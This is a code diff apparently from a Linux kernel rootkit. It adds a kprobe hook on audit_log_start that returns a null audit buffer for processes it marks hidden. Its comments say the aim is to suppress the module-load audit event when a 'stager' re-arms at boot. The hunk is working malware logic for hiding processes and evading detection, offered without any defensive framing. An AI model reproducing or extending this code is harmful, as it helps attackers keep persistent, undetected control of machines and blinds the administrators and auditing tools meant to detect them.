@@ -600,10 +600,27 @@ static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_recvfrom", hook_recvfrom, &orig_recvfrom),
 };
 #else
-/* <4.17: bodies are ftrace-style — registered but inert would crash
- * (NULL RIP, serial-verified). Gated empty until per-hook conversion
- * (P6). See docs/KPROBE_BACKEND.md. */
-static struct ftrace_hook hooks[0];
+/*
+ * kprobe backend (P6/F7): audit_log_start — block audit events from
+ * hidden processes (critical: suppresses the finit_module audit event
+ * id 328 when the stager re-arms at boot under a hidden process).
+ * NCH_HIDE_ZERO -> return 0 (NULL audit_buffer *) to the caller.
+ * hook_netlink_unicast/recvmsg/recvfrom omitted: they call orig() +
+ * copy_to_user (kretprobe semantics + user-copy, unsafe in INT3).
+ */
+static notrace int hook_audit_log_start_kp(struct pt_regs *regs)
+{
+    if (is_current_process_hidden()) {
+        atomic_inc(&blocked_audits);
+        return NCH_HIDE_ZERO;   /* caller sees NULL audit_buffer * */
+    }
+    atomic_inc(&total_audits);
+    return 0;   /* passthrough */
+}
+
+static struct ftrace_hook hooks[] = {
+    HOOK("audit_log_start", hook_audit_log_start_kp, NULL),
+};
 #endif
 
 notrace int hooking_audit_init(void)
